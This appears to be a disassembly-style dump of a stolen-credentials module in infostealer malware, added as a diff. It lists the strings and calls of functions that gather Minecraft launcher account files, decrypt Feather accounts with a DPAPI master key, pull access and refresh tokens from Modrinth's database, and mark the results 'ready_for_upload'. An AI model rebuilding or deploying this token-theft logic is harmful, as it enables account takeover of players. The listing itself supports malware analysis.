@@ -1,0 +1,276 @@
+MODULE app.handlers.minecraft
+=============================
+
+Names, texts and values used by each function, in machine code order.
+This is not source code. Branches and loops are not shown. Most logging calls are hidden.
+
+
+----------------------------------------------------------------------
+FUNCTION get_minecraft_files   (address 0xbe5e0, 10002 bytes)
+Developer description: Collect all Minecraft-related account files.
+
+  ('m0', 'scan')
+  'lunar_accounts.json'
+  'join'
+  '_USER_HOME'
+  'settings'
+  'game'
+  'accounts.json'
+  '.lunarclient'
+  'essential_accounts.json'
+  'join'
+  '_APPDATA'
+  'microsoft_accounts.json'
+  'gg.essential.mod'
+  'prismlauncher_accounts.json'
+  'join'
+  '_APPDATA'
+  'accounts.json'
+  'PrismLauncher'
+  'MINECRAFT'
+  ('path')
+  'ready_for_upload'
+  slice(None, 6, None)
+  'm1'
+  'Collected '
+  'path='
+  'files'
+  'HitFileCategory'
+  'HitFile'
+  ('m2', 'feath')
+  '_get_decrypted_feather_file'
+  'files'
+  ('m3', 'modr')
+  '_get_modrinth_file'
+  'files'
+  'append'
+  ('m4', 'srvlst')
+  '_get_server_list_file'
+  'files'
+  'append'
+  'm9'
+  'n'
+  'files'
+  'Minecraft files collected'
+  'count='
+
+----------------------------------------------------------------------
+FUNCTION _get_decrypted_feather_file   (address 0xc0d00, 7487 bytes)
+Developer description: Decrypt and return Feather account file.
+
+  'join'
+  '_APPDATA'
+  'account.txt'
+  '.feather'
+  'join'
+  '_APPDATA'
+  'Local State'
+  'Feather Launcher'
+  'Feather Local State not found'
+  'path='
+  'get_browser_dpapi_master_key'
+  'Failed to get Feather decryption key'
+  'Empty key'
+  'rb'
+  'read'
+  'gcm_decrypt'
+  'encrypted_data'
+  'Failed to decrypt Feather file'
+  'Decryption returned None'
+  'Decrypted Feather accounts'
+  'size='
+  'HitFile'
+  'feather_accounts.txt'
+  'HitFileCategory'
+  'MINECRAFT'
+  ('data')
+  'Feather decryption failed'
+
+----------------------------------------------------------------------
+FUNCTION _get_modrinth_file   (address 0xc2a40, 9234 bytes)
+Developer description: Extract accounts from Modrinth SQLite database.
+
+  'join'
+  '_APPDATA'
+  'app.db'
+  'ModrinthApp'
+  'tempfile'
+  'mkstemp'
+  ('.db')
+  ('suffix')
+  'close'
+  'shutil'
+  'copy2'
+  'sqlite3'
+  'connect'
+  'cursor'
+  ('SELECT username, uuid, access_token, refresh_token, expires FROM minecraft_users')
+  'execute'
+  'fetchall'
+  'close'
+  'Modrinth database empty'
+  'No accounts found'
+  'unlink'
+  'username'
+  'uuid'
+  2
+  'access_token'
+  3
+  'refresh_token'
+  4
+  'expires'
+  'accounts'
+  'json'
+  'dumps'
+  {'indent': 2}
+  'encode'
+  ('utf-8')
+  'Extracted Modrinth accounts'
+  'count='
+  'HitFile'
+  'modrinth_accounts.json'
+  'HitFileCategory'
+  'MINECRAFT'
+  ('data')
+  'unlink'
+  'Modrinth extraction failed'
+
+----------------------------------------------------------------------
+FUNCTION _nbt_read   (address 0xc4e60, 1476 bytes)
+Developer description: Read struct format from file.
+
+  'struct'
+  'calcsize'
+  'struct'
+  'unpack'
+  'read'
+
+----------------------------------------------------------------------
+FUNCTION _nbt_read_string   (address 0xc5430, 1473 bytes)
+Developer description: Read NBT string (length-prefixed UTF-8).
+
+  '_nbt_read'
+  '>H'
+  'read'
+  'decode'
+  ('utf-8')
+
+----------------------------------------------------------------------
+FUNCTION _nbt_read_payload   (address 0xc5a00, 11908 bytes)
+Developer description: Read NBT payload based on tag type.
+
+  '_TAG_BYTE'
+  '_nbt_read'
+  '>b'
+  '_TAG_SHORT'
+  '_nbt_read'
+  '>h'
+  '_TAG_INT'
+  '_nbt_read'
+  '>i'
+  '_TAG_LONG'
+  '_nbt_read'
+  '>q'
+  '_TAG_FLOAT'
+  '_nbt_read'
+  '>f'
+  '_TAG_DOUBLE'
+  '_nbt_read'
+  '>d'
+  '_TAG_BYTE_ARRAY'
+  '_nbt_read'
+  '>i'
+  'read'
+  '_TAG_STRING'
+  '_nbt_read_string'
+  '_TAG_LIST'
+  '_nbt_read'
+  '>b'
+  '_nbt_read'
+  '>i'
+  '_nbt_read_payload'
+  'f'
+  'items'
+  '_TAG_COMPOUND'
+  '>b'
+  '_TAG_END'
+  'tags'
+  '_nbt_read_payload'
+  '_nbt_read_string'
+  'f'
+  '_nbt_read'
+  'tags'
+  '_TAG_INT_ARRAY'
+  '_nbt_read'
+  '>i'
+  '_nbt_read'
+  '>'
+  'i'
+  '_TAG_LONG_ARRAY'
+  '_nbt_read'
+  '>i'
+  '_nbt_read'
+  '>'
+  'q'
+
+----------------------------------------------------------------------
+FUNCTION _read_nbt_file   (address 0xc8890, 4826 bytes)
+Developer description: Read and parse NBT file (handles gzip).
+
+  'rb'
+  'read'
+  'data'
+  slice(None, 2, None)
+  b'\x1f\x8b'
+  'gzip'
+  'decompress'
+  'BytesIO'
+  'data'
+  'BytesIO'
+  '_nbt_read'
+  '>b'
+  '_TAG_COMPOUND'
+  '_nbt_read_string'
+  '_nbt_read_payload'
+  '_TAG_COMPOUND'
+
+----------------------------------------------------------------------
+FUNCTION _get_server_list_file   (address 0xc9b70, 11201 bytes)
+Developer description: Extract Minecraft server list from servers.dat.
+
+  'join'
+  '_APPDATA'
+  'servers.dat'
+  '.minecraft'
+  '_read_nbt_file'
+  'get'
+  'servers'
+  '╔══════════════════════════════════════════╗'
+  '║           ⛏  SERVER LIST  ⛏             ║'
+  '╚══════════════════════════════════════════╝'
+  'get'
+  ('name', '???')
+  '???'
+  'get'
+  ('ip', '???')
+  '???'
+  'lines'
+  '  ┌─── ['
+  '] ───────────────────────────────'
+  'append'
+  '  │  Name:  '
+  'append'
+  '  │  IP:    '
+  'append'
+  ('  └────────────────────────────────────────')
+  'server_count'
+  'lines'
+  '\n'
+  'utf-8'
+  'Extracted server list'
+  'count='
+  'HitFile'
+  'Minecraft_Server_List.txt'
+  'HitFileCategory'
+  'MINECRAFT'
+  ('data')
